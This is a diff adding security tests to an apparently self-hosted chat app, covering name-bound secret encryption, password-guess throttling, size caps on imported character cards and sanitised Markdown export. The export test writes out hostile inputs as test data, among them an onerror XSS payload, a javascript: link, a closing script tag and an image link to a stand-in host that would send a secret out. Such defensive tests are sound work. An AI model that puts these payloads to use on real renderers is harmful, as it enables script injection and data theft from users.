@@ -135,3 +135,57 @@ test("a stored workflow cannot take a bundled template's name", async () => {
   const got = await W.getWorkflow(slug);
   assert.ok(got && !JSON.stringify(got).includes("Planted"), "the bundled file is what is drawn with");
 });
+
+test("a key is sealed with the name it is stored under: copied to another name it does not open", async () => {
+  const { encryptSecret, decryptSecret, isOldSecret } = await import("../../lib/server/secrets.ts");
+  const key = Buffer.alloc(32, 7);
+  const blob = encryptSecret("sk-or-real", key, "secret:openrouterApiKey");
+  assert.equal(decryptSecret(blob, key, "secret:openrouterApiKey"), "sk-or-real");
+  assert.equal(decryptSecret(blob, key, "secret:media:evil"), null, "one service's key under another's row");
+  assert.equal(decryptSecret(blob, key), null);
+  const old = encryptSecret("sk-old", key);
+  assert.ok(isOldSecret(old) && !isOldSecret(blob));
+  assert.equal(decryptSecret(old, key, "secret:media:img"), "sk-old", "keys saved before are still read");
+  // and a reader writes it back bound
+  const M = await import("../../lib/server/mediaConnections.ts");
+  const { getStore } = await import("../../lib/db/index.ts");
+  const { loadKey } = await import("../../lib/server/secrets.ts");
+  const real = loadKey(path.dirname(process.env.FABLE_DB_PATH));
+  getStore().setKv("secret:media:oldone", encryptSecret("sk-legacy", real));
+  assert.equal(M.connectionKey("oldone"), "sk-legacy");
+  assert.ok(!isOldSecret(getStore().getKv("secret:media:oldone")));
+  assert.equal(M.connectionKey("oldone"), "sk-legacy");
+});
+
+test("wrong passwords are answered one at a time, and a flood is refused unread", async () => {
+  const { GuessLimit } = await import("../../lib/security/access.ts");
+  const g = new GuessLimit(500, 4);
+  assert.deepEqual([g.wait(0), g.wait(0), g.wait(0), g.wait(100)], [0, 500, 1000, 1400], "however many arrive together");
+  assert.equal(g.full(100), false);
+  g.wait(100); g.wait(100);
+  assert.equal(g.full(100), true, "past the queue nothing with a password is looked at");
+  assert.equal(g.full(2000), false, "until it drains");
+  assert.equal(new GuessLimit().wait(5_000), 0, "a first mistake costs nothing");
+});
+
+test("a card cannot bring in more text than any real card holds", async () => {
+  const { CARD_CAPS } = await import("../../lib/cards/tavern.ts");
+  const big = "x".repeat(CARD_CAPS.text + 50), inline = `data:image/png;base64,${"A".repeat(CARD_CAPS.text + 50)}`;
+  const d = cardToCharacterDraft({ spec: "chara_card_v2", data: { name: "A", description: big, avatar: inline,
+    alternate_greetings: Array.from({ length: CARD_CAPS.list + 30 }, () => "y".repeat(CARD_CAPS.item + 5)),
+    tags: Array.from({ length: 999 }, (_, i) => `t${i}`), extensions: { junk: "z".repeat(CARD_CAPS.extensions) } } });
+  assert.equal(d.description.length, CARD_CAPS.text);
+  assert.equal(d.avatar, inline, "an inline picture is not text and is not cut");
+  assert.ok(d.alternateGreetings.length <= CARD_CAPS.list && d.alternateGreetings[0].length === CARD_CAPS.item);
+  assert.ok(d.tags.length <= CARD_CAPS.list);
+  assert.equal(d.cardExtensions, undefined, "a megabyte of extensions is dropped");
+});
+
+test("a Markdown export keeps a model's words as words", async () => {
+  const { md } = await import("../../lib/chat/chatExport.ts");
+  assert.equal(md('Hi <img src=x onerror=alert(1)> there'), 'Hi &lt;img src=x onerror=alert(1)> there');
+  assert.equal(md("![](https://evil.example/x?d=secret)"), String.raw`!\[](https://evil.example/x?d=secret)`, "a picture is not fetched from another site");
+  assert.equal(md("[here](javascript:alert(1)) [ok](https://a.example)"), "[here](#alert(1)) [ok](https://a.example)");
+  assert.equal(md("*She smiles.* \"I <3 rain, 2 < 3.\""), "*She smiles.* \"I <3 rain, 2 < 3.\"", "story marks and a plain < are left alone");
+  assert.equal(md("</script><!-- x -->"), "&lt;/script>&lt;!-- x -->");
+});
